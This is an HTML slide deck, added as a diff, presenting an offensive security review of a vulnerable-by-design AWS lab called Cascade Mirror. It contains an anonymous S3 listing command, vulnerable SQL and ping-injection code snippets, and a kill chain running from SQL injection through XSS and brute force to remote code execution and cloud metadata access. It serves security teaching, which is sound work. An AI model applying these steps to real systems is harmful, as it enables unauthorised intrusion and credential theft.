@@ -1,0 +1,521 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Cascade Mirror · Security Review</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Lato:ital,wght@0,300;0,400;0,700;0,900;1,400&family=Libre+Baskerville:ital@0;1&display=swap" rel="stylesheet">
+<style>
+:root{
+  --greige:#f7f2ee; --green:#003c30; --slate:#272529; --mint:#55a185;
+  --paper:#fff; --greige-d:#ede5de; --greige-dd:#ddd2c8; --muted:#6a656d; --soft:#8f8a92;
+  --mint-t:#e3f0e9; --mint-l:#a9d1bf; --green-t:#dde7e3; --green-2:#1d5a4b;
+  --taupe:#a38f7e; --red:#c8382e; --red-t:#f6e2de; --amber:#c98a1e; --amber-t:#f5ebd8;
+  --line:rgba(39,37,41,.10);
+  --shadow:0 1px 2px rgba(39,37,41,.05),0 10px 30px -12px rgba(39,37,41,.18);
+  --ease:cubic-bezier(.2,.75,.2,1);
+}
+*{box-sizing:border-box;margin:0;padding:0}
+html,body{height:100%;background:var(--greige);overflow:hidden}
+body{font-family:Lato,Arial,sans-serif;color:var(--slate);-webkit-font-smoothing:antialiased;text-rendering:optimizeLegibility}
+
+/* stage + slides */
+#stage{position:absolute;left:50%;top:50%;width:1920px;height:1080px;transform-origin:center center;overflow:hidden;background:var(--greige)}
+.slide{position:absolute;inset:0;opacity:0;visibility:hidden;transform:translateX(60px);transition:opacity .7s var(--ease),transform .9s var(--ease),visibility 0s linear .9s}
+.slide.past{transform:translateX(-60px)}
+.slide.active{opacity:1;visibility:visible;transform:none;transition:opacity .7s var(--ease),transform .9s var(--ease),visibility 0s}
+.rv{opacity:0;transform:translateY(28px);transition:opacity .8s var(--ease),transform .9s var(--ease);transition-delay:calc(var(--i,0) * 75ms + 180ms)}
+.rv.rl{transform:translateX(-36px)} .rv.rr{transform:translateX(36px)} .rv.rs{transform:scale(.9)} .rv.rf{transform:none}
+.slide.active .rv{opacity:1;transform:none}
+
+/* typography */
+.ttl{position:absolute;left:96px;right:96px;top:104px;font-weight:300;line-height:1.08;letter-spacing:.01em}
+.tl,.ttl span{font-weight:300;text-transform:uppercase;font-size:40px;letter-spacing:.06em;color:var(--slate)}
+.te,.ttl em{font-family:"Libre Baskerville",Georgia,serif;font-style:italic;font-weight:400;text-transform:lowercase;font-size:60px;color:var(--green);letter-spacing:-.005em}
+.num{font-family:"Libre Baskerville",Georgia,serif;font-style:italic;color:var(--green);line-height:1}
+.kick{font-weight:700;font-size:17px;letter-spacing:.22em;text-transform:uppercase;color:var(--mint)}
+.lbl{font-weight:700;font-size:15px;letter-spacing:.18em;text-transform:uppercase;color:var(--soft)}
+h3{font-weight:700;font-size:27px;line-height:1.2;color:var(--slate)}
+h4{font-weight:700;font-size:22px;line-height:1.25;color:var(--slate)}
+p,.p{font-size:22px;line-height:1.45;color:var(--muted)}
+.sm{font-size:19px;line-height:1.42;color:var(--muted)}
+.xs{font-size:15px;line-height:1.35;color:var(--soft)}
+b{font-weight:700;color:var(--slate)} .mono{font-family:ui-monospace,"SF Mono",Menlo,Consolas,monospace}
+
+/* chrome */
+.hd{position:absolute;left:96px;right:96px;top:56px;display:flex;justify-content:space-between;align-items:center}
+.trk{display:flex;align-items:center}
+.trk .st{display:flex;align-items:center;gap:10px;font-size:13px;font-weight:700;letter-spacing:.14em;text-transform:uppercase;color:#bfb6ae;transition:color .5s}
+.trk .st .d{width:12px;height:12px;border-radius:50%;background:var(--greige-dd);transition:all .5s var(--ease)}
+.trk .st.done .d{background:var(--mint)} .trk .st.done{color:#9aa79f}
+.trk .st.on{color:var(--green)} .trk .st.on .d{background:var(--green);box-shadow:0 0 0 5px rgba(85,161,133,.28)}
+.trk .bar{width:30px;height:2px;background:var(--greige-dd);margin:0 11px} .trk .bar.done{background:var(--mint)}
+.ft{position:absolute;left:96px;right:96px;bottom:34px;display:flex;justify-content:space-between;align-items:center}
+.ft .brand{font-size:13px;font-weight:900;letter-spacing:.14em;text-transform:uppercase;color:var(--green)}
+.ft .brand span{color:var(--soft);font-weight:700}
+.ft .meta{font-size:13px;font-weight:700;letter-spacing:.2em;color:var(--soft);text-transform:uppercase}
+.ft .meta .pg{color:var(--green);margin-left:18px}
+.body{position:absolute;left:96px;right:96px;top:262px;bottom:118px}
+
+/* components */
+.card{background:var(--paper);border-radius:22px;box-shadow:var(--shadow);border:1px solid rgba(39,37,41,.04);padding:30px}
+.card.g{background:var(--green);color:var(--greige)} .card.g p,.card.g .sm{color:#bcd3ca} .card.g h3,.card.g h4,.card.g b{color:#fff}
+.card.m{background:var(--mint-t);box-shadow:none} .card.gr{background:var(--greige-d);box-shadow:none}
+.card.r{background:var(--red-t);box-shadow:none} .card.a{background:var(--amber-t);box-shadow:none}
+.card.flat{box-shadow:none;border:1px solid var(--line)}
+.tile{display:inline-flex;align-items:center;justify-content:center;flex:none;width:62px;height:62px;border-radius:50%;background:var(--green);color:var(--greige)}
+.tile svg{width:48%;height:48%}
+.tile.sm{width:46px;height:46px} .tile.lg{width:88px;height:88px}
+.tile.m{background:var(--mint);color:#fff} .tile.w{background:#fff;color:var(--green)} .tile.l{background:var(--mint-t);color:var(--green)}
+.tile.r{background:var(--red);color:#fff} .tile.t{background:var(--taupe);color:#fff} .tile.s{background:var(--slate);color:#fff}
+.tile.a{background:var(--amber);color:#fff} .tile.gd{background:var(--greige-d);color:var(--green)} .tile.sq{border-radius:17px}
+.pill{display:inline-flex;align-items:center;justify-content:center;padding:6px 15px;border-radius:999px;font-size:13px;font-weight:700;letter-spacing:.1em;text-transform:uppercase;background:var(--mint-t);color:var(--green)}
+.pill.g{background:var(--green);color:#fff} .pill.m{background:var(--mint);color:#fff} .pill.r{background:var(--red);color:#fff} .pill.a{background:var(--amber);color:#fff} .pill.s{background:var(--slate);color:#fff} .pill.o{background:transparent;border:1.5px solid var(--line);color:var(--muted)}
+.row{display:flex;gap:26px} .col{display:flex;flex-direction:column;gap:22px}
+.g2{display:grid;grid-template-columns:1fr 1fr;gap:30px} .g3{display:grid;grid-template-columns:repeat(3,1fr);gap:26px} .g4{display:grid;grid-template-columns:repeat(4,1fr);gap:22px}
+.svgi{width:1em;height:1em;vertical-align:-.12em}
+
+/* terminal */
+.term{background:#071510;border-radius:16px;padding:22px 26px;font-family:ui-monospace,Menlo,Consolas,monospace;font-size:19px;line-height:1.6;color:#cfe9df;box-shadow:var(--shadow);overflow:hidden}
+.term .cmt{color:#6f8f84} .term .pr{color:var(--mint)} .term .o{color:#b6c7bf} .term .hl{color:#ffd9a8} .term .rd{color:#ff9b91}
+.term .bar{display:flex;gap:8px;margin-bottom:16px}
+.term .bar i{width:12px;height:12px;border-radius:50%;background:#2a3a33;display:inline-block}
+
+/* table */
+table.t{width:100%;border-collapse:collapse}
+table.t th{font-size:14px;font-weight:700;letter-spacing:.12em;text-transform:uppercase;color:var(--soft);text-align:left;padding:0 16px 14px}
+table.t td{padding:13px 16px;font-size:20px;border-top:1px solid var(--line)}
+table.t tr td:first-child{font-family:"Libre Baskerville",serif;font-style:italic;color:var(--green);width:52px}
+.sev{font-size:13px;font-weight:700;letter-spacing:.08em;text-transform:uppercase;padding:4px 12px;border-radius:999px;display:inline-block}
+.sev.c{background:var(--red);color:#fff} .sev.h{background:var(--red-t);color:var(--red)} .sev.m{background:var(--amber-t);color:var(--amber)} .sev.l{background:var(--greige-d);color:var(--muted)}
+
+/* att&ck matrix */
+.mx{display:grid;grid-template-columns:repeat(4,1fr);gap:16px}
+.mx .cl{background:var(--paper);border:1px solid var(--line);border-radius:16px;padding:18px;box-shadow:var(--shadow)}
+.mx .cl h5{font-size:13px;font-weight:900;letter-spacing:.1em;text-transform:uppercase;color:var(--green);margin-bottom:12px;padding-bottom:10px;border-bottom:2px solid var(--mint-t)}
+.mx .tq{margin-bottom:10px}
+.mx .tq .id{font-size:13px;font-weight:700;color:var(--mint);letter-spacing:.04em}
+.mx .tq .nm{font-size:16px;color:var(--slate);line-height:1.25}
+
+/* diagram */
+.dia{position:relative;width:100%;height:100%}
+.dia svg.wires{position:absolute;inset:0;overflow:visible;pointer-events:none}
+.node{position:absolute;transform:translate(-50%,-50%);display:flex;flex-direction:column;align-items:center;gap:8px;text-align:center}
+.node .box{width:64px;height:64px;border-radius:16px;display:flex;align-items:center;justify-content:center;background:#fff;border:2px solid var(--greige-dd);color:var(--green);box-shadow:var(--shadow)}
+.node .box svg{width:46%;height:46%}
+.node.on .box{border-color:var(--green);background:var(--green-t)}
+.node.crown .box{border-color:var(--red);background:var(--red-t);color:var(--red)}
+.node .cap{font-size:15px;font-weight:700;color:var(--slate)}
+.node .sub{font-size:13px;color:var(--soft);margin-top:-6px}
+.zone{position:absolute;border:1px dashed var(--greige-dd);border-radius:20px}
+.zone .zl{position:absolute;top:-12px;left:22px;background:var(--greige);padding:0 10px;font-size:13px;font-weight:900;letter-spacing:.14em;text-transform:uppercase;color:var(--taupe)}
+.draw{stroke-dasharray:1;stroke-dashoffset:1;transition:stroke-dashoffset 1.5s var(--ease);transition-delay:calc(var(--i,0) * 110ms + 400ms)}
+.slide.active .draw{stroke-dashoffset:0}
+.flow{stroke-dasharray:9 11;animation:flow 1.1s linear infinite}@keyframes flow{to{stroke-dashoffset:-20}}
+.pop{transform-box:fill-box;transform-origin:center;transform:scale(0);transition:transform .6s cubic-bezier(.3,1.6,.5,1);transition-delay:calc(var(--i,0) * 70ms + 400ms)}
+.slide.active .pop{transform:scale(1)}
+
+/* chain flow */
+.chain{display:flex;align-items:stretch;gap:0}
+.step{flex:1;text-align:center;position:relative;padding:0 6px}
+.step .st-ic{margin:0 auto 14px}
+.step h4{font-size:18px} .step .sm{font-size:15px;margin-top:4px}
+.step:not(:last-child):after{content:"";position:absolute;top:31px;right:-10px;width:20px;height:20px;border-top:2.5px solid var(--mint);border-right:2.5px solid var(--mint);transform:rotate(45deg)}
+.esc{height:6px;border-radius:999px;background:linear-gradient(90deg,var(--mint),var(--amber),var(--red));margin-top:30px}
+
+/* cover */
+.cover .bgshape{position:absolute;right:-240px;top:-240px;width:900px;height:900px;border-radius:50%;background:radial-gradient(circle,var(--mint-t),transparent 62%);opacity:.8}
+
+/* controls */
+#ctrl{position:fixed;right:26px;bottom:22px;display:flex;align-items:center;gap:10px;z-index:50;transition:opacity .4s}
+#ctrl.hide{opacity:0;pointer-events:none}
+.cbtn{width:44px;height:44px;border-radius:50%;border:1px solid var(--line);background:rgba(255,255,255,.85);backdrop-filter:blur(6px);display:flex;align-items:center;justify-content:center;cursor:pointer;color:var(--green)}
+.cbtn:hover{background:#fff} .cbtn svg{width:20px;height:20px}
+#pg{font-size:13px;font-weight:700;letter-spacing:.1em;color:var(--muted);background:rgba(255,255,255,.85);padding:10px 14px;border-radius:999px;border:1px solid var(--line)}
+#progress{position:fixed;left:0;top:0;height:4px;background:var(--mint);width:0;z-index:60;transition:width .5s var(--ease)}
+</style>
+</head>
+<body>
+
+<!-- icon symbols -->
+<svg width="0" height="0" style="position:absolute" aria-hidden="true"><defs>
+<symbol id="ic-globe" viewBox="0 0 24 24"><g fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="12" cy="12" r="9"/><path d="M3 12h18M12 3c3 3 3 15 0 18M12 3c-3 3-3 15 0 18"/></g></symbol>
+<symbol id="ic-server" viewBox="0 0 24 24"><g fill="currentColor"><rect x="3" y="4" width="18" height="7" rx="2"/><rect x="3" y="13" width="18" height="7" rx="2"/></g><g fill="#fff"><circle cx="7" cy="7.5" r="1.1"/><circle cx="7" cy="16.5" r="1.1"/></g></symbol>
+<symbol id="ic-bucket" viewBox="0 0 24 24"><g fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M4 7c0-1.7 3.6-3 8-3s8 1.3 8 3-3.6 3-8 3-8-1.3-8-3z"/><path d="M4 7v10c0 1.7 3.6 3 8 3s8-1.3 8-3V7"/></g></symbol>
+<symbol id="ic-lock" viewBox="0 0 24 24"><path fill="currentColor" d="M6 10V8a6 6 0 1 1 12 0v2h1a2 2 0 0 1 2 2v7a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-7a2 2 0 0 1 2-2h1zm2 0h8V8a4 4 0 1 0-8 0v2z"/></symbol>
+<symbol id="ic-key" viewBox="0 0 24 24"><path fill="currentColor" d="M14 2a6 6 0 0 0-5.7 7.9L2 16.2V22h5.8v-3h3v-3h2.3l.9-.9A6 6 0 1 0 14 2zm2.5 5.5a1.6 1.6 0 1 1 0-3.2 1.6 1.6 0 0 1 0 3.2z"/></symbol>
+<symbol id="ic-term" viewBox="0 0 24 24"><g fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="4" width="18" height="16" rx="2"/><path d="M7 9l3 3-3 3M13 15h4"/></g></symbol>
+<symbol id="ic-bug" viewBox="0 0 24 24"><g fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><rect x="8" y="8" width="8" height="11" rx="4"/><path d="M12 8V5M9 6l-1-2M15 6l1-2M8 12H4M16 12h4M8 16H4.5M16 16h3.5"/></g></symbol>
+<symbol id="ic-bolt" viewBox="0 0 24 24"><path fill="currentColor" d="M13 2 4 14h6l-1 8 9-12h-6l1-8z"/></symbol>
+<symbol id="ic-cloud" viewBox="0 0 24 24"><path fill="currentColor" d="M7 18a5 5 0 0 1-.5-9.97A6 6 0 0 1 18 8.5a4.5 4.5 0 0 1-.5 9.5H7z"/></symbol>
+<symbol id="ic-shield" viewBox="0 0 24 24"><path fill="currentColor" d="M12 2 20 5v6c0 5-3.5 9-8 11-4.5-2-8-6-8-11V5l8-3z"/></symbol>
+<symbol id="ic-user" viewBox="0 0 24 24"><g fill="currentColor"><circle cx="12" cy="8" r="4"/><path d="M4 20c0-4 3.6-6 8-6s8 2 8 6v1H4z"/></g></symbol>
+<symbol id="ic-warn" viewBox="0 0 24 24"><path fill="currentColor" d="M12 2 1 21h22L12 2zm0 6 .9 7h-1.8L12 8zm0 9.2a1.2 1.2 0 1 1 0 2.4 1.2 1.2 0 0 1 0-2.4z"/></symbol>
+<symbol id="ic-wrench" viewBox="0 0 24 24"><path fill="currentColor" d="M21 7a5 5 0 0 1-6.6 4.7l-7 7a2.1 2.1 0 1 1-3-3l7-7A5 5 0 0 1 16.5 2l-2.6 2.6 1.5 3.5 3.5 1.5L21.4 7z"/></symbol>
+<symbol id="ic-search" viewBox="0 0 24 24"><g fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round"><circle cx="11" cy="11" r="7"/><path d="M20 20l-4-4"/></g></symbol>
+<symbol id="ic-route" viewBox="0 0 24 24"><g fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><circle cx="5" cy="5" r="2.4"/><circle cx="19" cy="19" r="2.4"/><path d="M7.4 5H14a3 3 0 0 1 0 6H10a3 3 0 0 0 0 6h6.6"/></g></symbol>
+<symbol id="ic-crown" viewBox="0 0 24 24"><path fill="currentColor" d="M3 7l4 4 5-7 5 7 4-4-2 12H5L3 7zm2 14h14v2H5z"/></symbol>
+<symbol id="ic-check" viewBox="0 0 24 24"><path fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round" d="M4 12l5 5L20 6"/></symbol>
+<symbol id="ic-chev" viewBox="0 0 24 24"><path fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round" d="M9 6l6 6-6 6"/></symbol>
+<symbol id="ic-doc" viewBox="0 0 24 24"><path fill="currentColor" d="M6 2h8l4 4v16H6V2zm8 1.5V7h3.5L14 3.5zM8 11h8v1.6H8zm0 4h8v1.6H8z"/></symbol>
+</defs></svg>
+
+<div id="progress"></div>
+<div id="stage">
+
+<!-- ============ 1 · COVER ============ -->
+<section class="slide cover" data-title="Cascade Mirror — Security Review" data-notes="Offensive security review of the Cascade Mirror AWS environment. Presented by Taha Marouani and Louay Hammoudi.">
+  <div class="bgshape"></div>
+  <div class="rv rf" style="position:absolute;left:96px;top:70px">
+    <div class="ft-brand" style="font-size:20px;font-weight:900;letter-spacing:.18em;text-transform:uppercase;color:var(--green)">≋ Cascade Mirror</div>
+  </div>
+  <div style="position:absolute;left:96px;top:300px;width:1000px">
+    <div class="kick rv">Offensive Security Review · AWS Cloud Range</div>
+    <div class="rv" style="margin-top:30px"><span class="tl" style="font-size:44px;display:block">BREAKING</span><span class="te" style="font-size:132px;line-height:1.02">cascade mirror</span></div>
+    <div class="rv" style="margin-top:22px;line-height:1.25"><span class="tl" style="font-size:28px">A VULNERABLE-BY-DESIGN</span><br><span class="te" style="font-size:44px">cloud attack range, end to end</span></div>
+    <div class="rv" style="margin-top:64px;display:flex;gap:70px">
+      <div><div class="lbl">Presented by</div><div style="font-size:24px;font-weight:700;margin-top:8px">Taha Marouani</div><div style="font-size:24px;font-weight:700">Louay Hammoudi</div></div>
+      <div><div class="lbl">Engagement</div><div style="font-size:24px;font-weight:700;margin-top:8px">Authorised lab · 2025–2026</div></div>
+    </div>
+  </div>
+  <!-- mini attack path -->
+  <div class="rv rs" style="position:absolute;right:120px;top:300px;width:620px;height:460px">
+    <div class="dia">
+      <svg class="wires" viewBox="0 0 620 460" preserveAspectRatio="none">
+        <path class="draw" style="--i:0" d="M80 60 L310 60" fill="none" stroke="var(--greige-dd)" stroke-width="2" pathLength="1"/>
+        <path class="draw" style="--i:1" d="M310 60 L310 230" fill="none" stroke="var(--greige-dd)" stroke-width="2" pathLength="1"/>
+        <path class="draw" style="--i:2" d="M310 230 L310 390" fill="none" stroke="var(--greige-dd)" stroke-width="2" pathLength="1"/>
+        <path class="flow" d="M80 60 L310 60 L310 230 L310 390" fill="none" stroke="var(--red)" stroke-width="3" opacity=".9"/>
+      </svg>
+      <div class="node pop" style="--i:0;left:80px;top:60px"><div class="box" style="color:var(--taupe)"><svg><use href="#ic-globe"/></svg></div><div class="cap">Internet</div></div>
+      <div class="node on pop" style="--i:1;left:310px;top:60px"><div class="box"><svg><use href="#ic-server"/></svg></div><div class="cap">Public web</div></div>
+      <div class="node on pop" style="--i:2;left:310px;top:230px"><div class="box"><svg><use href="#ic-route"/></svg></div><div class="cap">Internal host</div></div>
+      <div class="node crown pop" style="--i:3;left:310px;top:390px"><div class="box"><svg><use href="#ic-crown"/></svg></div><div class="cap">Root + cloud keys</div></div>
+    </div>
+  </div>
+</section>
+
+<!-- ============ 2 · WHAT WE'RE FACING ============ -->
+<section class="slide" data-sec="0" data-kick="What we're facing" data-title="The target" data-notes="A fictional startup that shipped fast and left security for later. One public web app, a hidden internal host, nine weaknesses that chain into full compromise.">
+  <h2 class="ttl rv"><span>A STARTUP THAT</span> <em>shipped fast</em> <span>AND LEFT THE</span> <em>doors open</em></h2>
+  <div class="body" style="display:grid;grid-template-columns:1fr 1fr;gap:44px">
+    <div class="card rv rl" style="padding:40px">
+      <div class="kick">The scenario</div>
+      <p style="font-size:26px;line-height:1.45;color:var(--slate);margin-top:18px"><b>Cascade Mirror</b> is a community CDN &amp; package mirror — three engineers, moving fast, no security team.</p>
+      <p style="margin-top:18px">A real product with a real attack surface: a public website backed by AWS, a private build host, and the kind of shortcuts every early startup makes.</p>
+      <div class="row" style="margin-top:28px;gap:14px;flex-wrap:wrap">
+        <span class="pill o">Flask + nginx</span><span class="pill o">AWS EC2</span><span class="pill o">S3 buckets</span><span class="pill o">IAM role</span><span class="pill o">Docker</span>
+      </div>
+    </div>
+    <div class="col rv rr">
+      <div class="card g" style="display:flex;align-items:center;gap:26px;padding:34px"><span class="tile m"><svg><use href="#ic-server"/></svg></span><div><div class="num" style="font-size:52px">1</div><div class="sm">public web box, exposed to the internet</div></div></div>
+      <div class="card m" style="display:flex;align-items:center;gap:26px;padding:34px"><span class="tile"><svg><use href="#ic-route"/></svg></span><div><div class="num" style="font-size:52px">1</div><div class="sm" style="color:var(--green-2)">hidden internal host, reachable only by pivot</div></div></div>
+      <div class="card r" style="display:flex;align-items:center;gap:26px;padding:34px"><span class="tile r"><svg><use href="#ic-warn"/></svg></span><div><div class="num" style="font-size:52px;color:var(--red)">9</div><div class="sm" style="color:var(--red)">findings — chained to <b style="color:var(--red)">root + cloud keys</b></div></div></div>
+    </div>
+  </div>
+</section>
+
+<!-- ============ 3 · INFRASTRUCTURE DESIGN ============ -->
+<section class="slide" data-sec="0" data-kick="Infrastructure design" data-title="The infrastructure" data-notes="One public web box in the default VPC runs the Flask app behind nginx and carries an over-privileged IAM role with IMDSv1 enabled. A public S3 bucket serves assets and leaks a backup; a private bucket holds the SSH key. The ci-worker runs as an internal container.">
+  <h2 class="ttl rv"><span>ONE PUBLIC DOOR,</span> <em>one hidden room</em></h2>
+  <div class="body">
+    <div class="dia">
+      <!-- zones -->
+      <div class="zone rv" style="left:0;top:40px;width:470px;height:470px"><span class="zl">Public · Internet</span></div>
+      <div class="zone rv" style="left:510px;top:40px;width:560px;height:470px"><span class="zl">AWS VPC · eu-north-1</span></div>
+      <div class="zone rv" style="left:1120px;top:40px;width:440px;height:470px"><span class="zl">Cloud storage · S3</span></div>
+      <svg class="wires" viewBox="0 0 1560 560" preserveAspectRatio="none">
+        <path class="draw" style="--i:0" d="M190 275 L700 275" fill="none" stroke="var(--greige-dd)" stroke-width="2.4" pathLength="1"/>
+        <path class="draw" style="--i:1" d="M820 275 L980 275" fill="none" stroke="var(--greige-dd)" stroke-width="2.4" pathLength="1"/>
+        <path class="draw" style="--i:2" d="M760 210 C 760 110, 1240 110, 1300 180" fill="none" stroke="var(--mint)" stroke-width="2.4" pathLength="1"/>
+        <path class="draw" style="--i:3" d="M760 340 C 760 440, 1240 440, 1300 380" fill="none" stroke="var(--mint)" stroke-width="2.4" pathLength="1"/>
+        <path class="flow" d="M190 275 L700 275" fill="none" stroke="var(--red)" stroke-width="3" opacity=".85"/>
+      </svg>
+      <div class="node pop" style="--i:0;left:120px;top:275px"><div class="box" style="color:var(--taupe)"><svg><use href="#ic-globe"/></svg></div><div class="cap">Attacker</div><div class="sub">:80 · :22</div></div>
+      <div class="node on pop" style="--i:1;left:760px;top:275px"><div class="box" style="width:112px;height:112px"><svg><use href="#ic-server"/></svg></div><div class="cap">cascade-web · EC2</div><div class="sub">nginx → Flask · IAM role · IMDSv1</div></div>
+      <div class="node pop" style="--i:2;left:1040px;top:275px"><div class="box"><svg><use href="#ic-route"/></svg></div><div class="cap">ci-worker</div><div class="sub">internal container 172.17.0.2</div></div>
+      <div class="node pop" style="--i:3;left:1300px;top:180px"><div class="box" style="border-color:var(--amber);background:var(--amber-t);color:var(--amber)"><svg><use href="#ic-bucket"/></svg></div><div class="cap">assets bucket</div><div class="sub">PUBLIC list + backup</div></div>
+      <div class="node pop" style="--i:4;left:1300px;top:380px"><div class="box" style="border-color:var(--green);background:var(--green-t)"><svg><use href="#ic-key"/></svg></div><div class="cap">private bucket</div><div class="sub">holds SSH deploy key</div></div>
+    </div>
+  </div>
+</section>
+
+<!-- ============ 4 · VULNERABILITIES ============ -->
+<section class="slide" data-sec="1" data-kick="The findings" data-title="Vulnerabilities" data-notes="Nine findings across cloud, app and host layers. Two criticals (SQLi and RCE) plus the cloud metadata issue are the spine of the chain.">
+  <h2 class="ttl rv"><span>NINE WEAKNESSES,</span> <em>one chain</em></h2>
+  <div class="body">
+    <table class="t rv">
+      <thead><tr><th>#</th><th>Weakness</th><th>Where</th><th>Layer</th><th style="text-align:right">Severity</th></tr></thead>
+      <tbody>
+        <tr class="rv"><td>1</td><td><b>Public S3 bucket</b> — anonymous list &amp; get</td><td class="mono">assets bucket</td><td>Cloud</td><td style="text-align:right"><span class="sev h">High</span></td></tr>
+        <tr class="rv"><td>2</td><td><b>Leaked archive</b> — config &amp; source in a public object</td><td class="mono">internal/…-src.zip</td><td>Cloud</td><td style="text-align:right"><span class="sev h">High</span></td></tr>
+        <tr class="rv"><td>3</td><td><b>SQL injection</b> — UNION, dumps staff</td><td class="mono">/search</td><td>App</td><td style="text-align:right"><span class="sev c">Critical</span></td></tr>
+        <tr class="rv"><td>4</td><td><b>OS command injection</b> — behind weak validation</td><td class="mono">/admin/upstream</td><td>App</td><td style="text-align:right"><span class="sev c">Critical</span></td></tr>
+        <tr class="rv"><td>5</td><td><b>IMDSv1 + over-privileged role</b></td><td class="mono">169.254.169.254</td><td>Cloud</td><td style="text-align:right"><span class="sev h">High</span></td></tr>
+        <tr class="rv"><td>6</td><td><b>Private key in bucket</b> → lateral move</td><td class="mono">private bucket</td><td>Cloud</td><td style="text-align:right"><span class="sev h">High</span></td></tr>
+        <tr class="rv"><td>7</td><td><b>Local privilege escalation</b> — sudo / cron</td><td class="mono">ci-worker</td><td>Host</td><td style="text-align:right"><span class="sev h">High</span></td></tr>
+        <tr class="rv"><td>8</td><td><b>Stored XSS</b> · <b>no rate limiting</b></td><td class="mono">/report · /login</td><td>App</td><td style="text-align:right"><span class="sev m">Medium</span></td></tr>
+        <tr class="rv"><td>9</td><td><b>Storage exposure</b> — asset URLs reveal the bucket</td><td class="mono">page source</td><td>Cloud</td><td style="text-align:right"><span class="sev l">Low</span></td></tr>
+      </tbody>
+    </table>
+  </div>
+</section>
+
+<!-- ============ 5 · S3 DEEP DIVE ============ -->
+<section class="slide" data-sec="1" data-kick="Cloud · low-hanging fruit" data-title="The open bucket" data-notes="The homepage loads assets from an S3 URL. The bucket allows anonymous listing, which exposes a backup archive containing an .env with credentials and deploy notes that point at the internal host and the IAM role.">
+  <h2 class="ttl rv"><span>THE WEBSITE'S OWN SOURCE</span> <em>names the bucket</em></h2>
+  <div class="body" style="display:grid;grid-template-columns:1.15fr .85fr;gap:40px">
+    <div class="term rv rl">
+      <div class="bar"><i></i><i></i><i></i></div>
+      <div><span class="cmt"># page source → a *.s3.amazonaws.com URL → try listing it</span></div>
+      <div><span class="pr">$</span> aws s3 ls <span class="hl">--no-sign-request</span> s3://cascade-mirror-assets --recursive</div>
+      <div class="o">  internal/cascade-mirror-1.8.2-src.zip</div>
+      <div class="o">  static/css/dashboard.css</div>
+      <div style="margin-top:12px"><span class="pr">$</span> unzip *-src.zip &amp;&amp; cat notes.md routes_excerpt.py</div>
+      <div class="rd">  sql = "… WHERE name LIKE '%" + q + "%'"</div>
+      <div class="rd">  ping -c 1 " + host   # console tool</div>
+      <div class="o">  # notes: staff accounts are first.last</div>
+    </div>
+    <div class="col rv rr">
+      <div class="card r" style="padding:30px"><div class="row" style="align-items:center;gap:18px"><span class="tile r sm"><svg><use href="#ic-bucket"/></svg></span><h4 style="color:var(--red)">Anonymous read</h4></div><p class="sm" style="margin-top:14px">Block Public Access was turned off and a <span class="mono">*</span> principal policy granted <span class="mono">ListBucket</span> + <span class="mono">GetObject</span>.</p></div>
+      <div class="card a" style="padding:30px"><div class="row" style="align-items:center;gap:18px"><span class="tile a sm"><svg><use href="#ic-key"/></svg></span><h4 style="color:var(--amber)">Source leak</h4></div><p class="sm" style="margin-top:14px;color:var(--amber)">A dev's leftover archive exposes config, the raw search query and the console's ping tool — the two bugs to chase.</p></div>
+    </div>
+  </div>
+</section>
+
+<!-- ============ 6 · WEB EXPLOITATION ============ -->
+<section class="slide" data-sec="1" data-kick="Application tier" data-title="The web tier falls" data-notes="Three classic web bugs, each a path to the admin console: a UNION SQL injection that dumps and cracks the admin hash, a stored XSS that fires in the admin view, and a login with no rate limiting.">
+  <h2 class="ttl rv"><span>THREE CLASSIC BUGS,</span> <em>one admin session</em></h2>
+  <div class="body g3">
+    <div class="card rv" style="display:flex;flex-direction:column;gap:16px"><span class="tile r"><svg><use href="#ic-search"/></svg></span><h3>SQL injection</h3><p class="sm"><span class="mono">/search</span> builds SQL by string concat. A 5-column UNION dumps the <span class="mono">staff</span> table; <span class="mono">j.okafor</span>'s MD5 cracks to <span class="mono">letmein123</span>.</p><span class="pill r" style="margin-top:auto">Critical · account takeover</span></div>
+    <div class="card rv" style="display:flex;flex-direction:column;gap:16px"><span class="tile t"><svg><use href="#ic-bug"/></svg></span><h3>Stored XSS</h3><p class="sm">A “report broken package” form stores raw HTML that renders unescaped in the admin console — session theft in the reviewer's browser.</p><span class="pill a" style="margin-top:auto">Medium · session hijack</span></div>
+    <div class="card rv" style="display:flex;flex-direction:column;gap:16px"><span class="tile s"><svg><use href="#ic-lock"/></svg></span><h3>No rate limiting</h3><p class="sm">The login has no lockout or throttle, so a wordlist attack (hydra) walks straight onto the same weak admin password.</p><span class="pill a" style="margin-top:auto">Medium · brute force</span></div>
+  </div>
+</section>
+
+<!-- ============ 7 · KILL CHAIN ============ -->
+<section class="slide" data-sec="2" data-kick="The kill chain" data-title="The kill chain" data-notes="Seven steps from the outside to root, each one unlocking the next, with severity escalating from recon to full compromise.">
+  <h2 class="ttl rv"><span>FROM THE OUTSIDE</span> <em>to root, in seven moves</em></h2>
+  <div class="body" style="display:flex;flex-direction:column;justify-content:center">
+    <div class="chain rv">
+      <div class="step"><span class="tile l st-ic"><svg><use href="#ic-search"/></svg></span><h4>Recon</h4><div class="sm">nmap · page source · DNS</div></div>
+      <div class="step"><span class="tile l st-ic"><svg><use href="#ic-bucket"/></svg></span><h4>S3 loot</h4><div class="sm">list bucket · src zip</div></div>
+      <div class="step"><span class="tile l st-ic"><svg><use href="#ic-search"/></svg></span><h4>SQLi</h4><div class="sm">dump + crack admin</div></div>
+      <div class="step"><span class="tile st-ic"><svg><use href="#ic-bolt"/></svg></span><h4>RCE</h4><div class="sm">shell as www-data</div></div>
